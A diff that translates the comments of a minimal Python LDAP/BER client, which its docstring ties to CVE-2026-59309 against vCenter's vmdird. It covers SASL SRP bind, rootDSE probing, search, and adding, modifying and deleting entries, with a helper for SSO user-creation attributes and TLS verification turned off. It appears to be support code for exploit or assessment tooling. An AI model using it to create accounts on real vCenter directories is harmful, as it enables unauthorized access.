@@ -1,15 +1,15 @@
-"""极简 BER / LDAP 客户端（CVE-2026-59309 所需子集）。
+"""Minimal BER/LDAP client implementing the subset required for CVE-2026-59309.
 
-支持：匿名/SASL bind、Search、Add、Modify、Delete、Unbind；
-可选 SASL 安全层由外部注入（self.layer 需实现 wrap/unwrap，见 srp59309.SRPLayer），
-通过 duck-typing 解耦，避免模块循环依赖。
+Supports anonymous and SASL bind, Search, Add, Modify, Delete, and Unbind.
+An optional SASL security layer is injected through self.layer and must provide wrap/unwrap methods.
+Duck typing avoids a circular module dependency.
 """
 import re
 import socket
 import ssl
 
 
-# ---------------- BER 编码 ----------------
+# ---------------- BER encoding ----------------
 
 def ber_len(n):
     if n < 0x80:
@@ -52,7 +52,7 @@ def ber_seq(*parts):
 
 
 def ber_parse_tlv(data, off=0):
-    """返回 (tag, value, next_off)。"""
+    """Return (tag, value, next_offset)."""
     tag = data[off]
     off += 1
     l = data[off]
@@ -70,7 +70,7 @@ def ber_parse_tlv(data, off=0):
 
 
 def ber_children(data):
-    """解析 constructed 值内部的子 TLV 列表。"""
+    """Parse child TLVs inside a constructed value."""
     out = []
     off = 0
     while off < len(data):
@@ -79,14 +79,14 @@ def ber_children(data):
     return out
 
 
-# ---------------- 连接与消息 IO ----------------
+# ---------------- Connection and message I/O ----------------
 
 class LDAPConn:
-    """LDAP 连接：SASL SRP bind + 查询/增改删，支持可选安全层。"""
+    """LDAP connection supporting SASL SRP bind, CRUD operations, and an optional security layer."""
 
     def __init__(self, sock):
         self.sock = sock
-        self.layer = None      # SRPLayer 或 None（明文）
+        self.layer = None      # SRPLayer or None for plaintext
         self.msgid = 0
 
     def _readn(self, n):
@@ -94,7 +94,7 @@ class LDAPConn:
         while len(buf) < n:
             d = self.sock.recv(n - len(buf))
             if not d:
-                raise ConnectionError("连接被对端关闭")
+                raise ConnectionError("The peer closed the connection")
             buf += d
         return buf
 
@@ -104,12 +104,12 @@ class LDAPConn:
         if l1 & 0x80:
             nb = l1 & 0x7F
             if nb == 0:
-                raise ValueError("LDAP 响应含不定长(0x80)编码，无法解析")
+                raise ValueError("The LDAP response uses unsupported indefinite-length encoding (0x80)")
             ln = int.from_bytes(self._readn(nb), "big")
         else:
             ln = l1
         if tag != 0x30:
-            raise ValueError("LDAP 帧顶层 tag=0x%02x（预期 0x30 SEQUENCE）" % tag)
+            raise ValueError("LDAP top-level tag is 0x%02x; expected 0x30 SEQUENCE" % tag)
         return tag, self._readn(ln)
 
     def send_op(self, op_bytes):
@@ -122,14 +122,14 @@ class LDAPConn:
         return self.msgid
 
     def recv_op(self):
-        """返回 (msgid, tag, value)。"""
+        """Return (message_id, tag, value)."""
         if self.layer:
             n = int.from_bytes(self._readn(4), "big")
             if n > 16 * 1024 * 1024:
-                raise ValueError("安全层帧长 %d 超过 16MB 上限" % n)
+                raise ValueError("Security-layer frame length %d exceeds the 16 MiB limit" % n)
             pdu = self.layer.unwrap(self._readn(n))
         else:
-            _tag, pdu = self._read_tlv()   # 顶层 SEQUENCE，pdu 为其内容
+            _tag, pdu = self._read_tlv()   # Top-level SEQUENCE; pdu contains its value
         t_id, v_id, off = ber_parse_tlv(pdu, 0)
         t_op, v_op, _ = ber_parse_tlv(pdu, off)
         return int.from_bytes(v_id, "big"), t_op, v_op
@@ -149,7 +149,7 @@ def connect_ldap(host, port, use_tls=False, timeout=8):
     s = socket.create_connection((host, port), timeout=timeout)
     s.settimeout(timeout)
     if use_tls:
-        # vCenter 出厂自签证书，测试工具按惯例不校验（见仓库 README 安全说明）
+        # vCenter commonly uses a self-signed certificate. Assessment mode does not validate it; see README.
         ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_CLIENT)
         ctx.check_hostname = False
         ctx.verify_mode = ssl.CERT_NONE
@@ -157,13 +157,13 @@ def connect_ldap(host, port, use_tls=False, timeout=8):
     return LDAPConn(s)
 
 
-# ---------------- LDAP 操作构造与解析 ----------------
+# ---------------- LDAP operation construction and parsing ----------------
 
 USER_OBJECT_CLASSES = ("top", "person", "organizationalPerson", "user")
 
 
 def user_attrs(user, password, domain):
-    """SSO 用户创建属性集（vmdird schema，三处调用共用）。"""
+    """Build SSO user attributes for the vmdird schema."""
     return [("objectClass", list(USER_OBJECT_CLASSES)),
             ("cn", [user]), ("sn", [domain]), ("givenName", [user]),
             ("sAMAccountName", [user]),
@@ -183,10 +183,10 @@ def op_bind_sasl(mech=b"SRP", creds=None):
 
 
 def parse_bind_response(val):
-    """返回 (resultCode, diag, serverSaslCreds)。
+    """Return (result_code, diagnostic_message, server_sasl_credentials).
 
-    LDAPResult 字段序固定：resultCode(ENUM), matchedDN(OCTET),
-    errorMessage(OCTET), [serverSaslCreds(0x87)] —— matchedDN 不能当诊断文本。
+    LDAPResult fields are ordered as resultCode, matchedDN,
+    errorMessage, and optional serverSaslCreds; matchedDN is not diagnostic text.
     """
     code, diag, creds = None, b"", None
     for i, (tag, v) in enumerate(ber_children(val)):
@@ -194,7 +194,7 @@ def parse_bind_response(val):
             code = int.from_bytes(v, "big")
         elif tag == 0x87:
             creds = v
-        elif tag == 0x04 and i != 1:      # 跳过 matchedDN（第 2 个子项）
+        elif tag == 0x04 and i != 1:      # Skip matchedDN, the second child
             diag = v
     return code, diag, creds
 
@@ -215,7 +215,7 @@ def op_search(base, scope=2, ffilter="(objectClass=*)", attrs=None):
     else:
         m = re.fullmatch(r"\(([^=()]+)=([^*)]+)\)", ffilter.strip())
         if not m:
-            raise ValueError("仅支持 (attr=value) 形式的过滤器")
+            raise ValueError("Only simple (attribute=value) filters are supported")
         f = tlv(0xA3, ber_str(m.group(1).encode()) + ber_str(m.group(2).encode()))
     attrlist = b"".join(ber_str(a.encode()) for a in (attrs or []))
     body = (ber_str(base.encode()) + ber_int(scope) + ber_int(0) +
@@ -246,7 +246,7 @@ def op_delete(dn):
 
 
 def collect_search(conn):
-    """循环收 SearchResultEntry 直到 Done。返回 (entries, doneCode)。"""
+    """Collect SearchResultEntry messages until Done and return (entries, done_code)."""
     entries = []
     while True:
         _, tag, val = conn.recv_op()
@@ -267,20 +267,20 @@ def collect_search(conn):
         elif tag == 0x65:
             code, _ = parse_ldap_result(val)
             return entries, code
-        # 其余（searchResRef 等）忽略
+        # Ignore remaining response types such as searchResRef
 
 
 def has_srp(mechs):
-    """判断 SASL 机制列表是否含 SRP。
+    """Return whether the advertised SASL mechanisms include SRP.
 
-    vmdird 的 rootDSE 可能把机制作为单个含空格的值返回（如 "GSSAPI SRP"），
-    按列表元素 `in` 判断会漏判 —— 统一用子串判断。
+    vmdird can return mechanisms as one space-separated value such as "GSSAPI SRP",
+    so substring matching is required.
     """
     return any("SRP" in str(m).upper() for m in (mechs or []))
 
 
 def root_dse_probe(host, port, use_tls=False, timeout=8):
-    """匿名读取 rootDSE：supportedSASLMechanisms / namingContexts。"""
+    """Read supportedSASLMechanisms and namingContexts anonymously from rootDSE."""
     conn = connect_ldap(host, port, use_tls, timeout)
     try:
         conn.send_op(op_bind_simple())
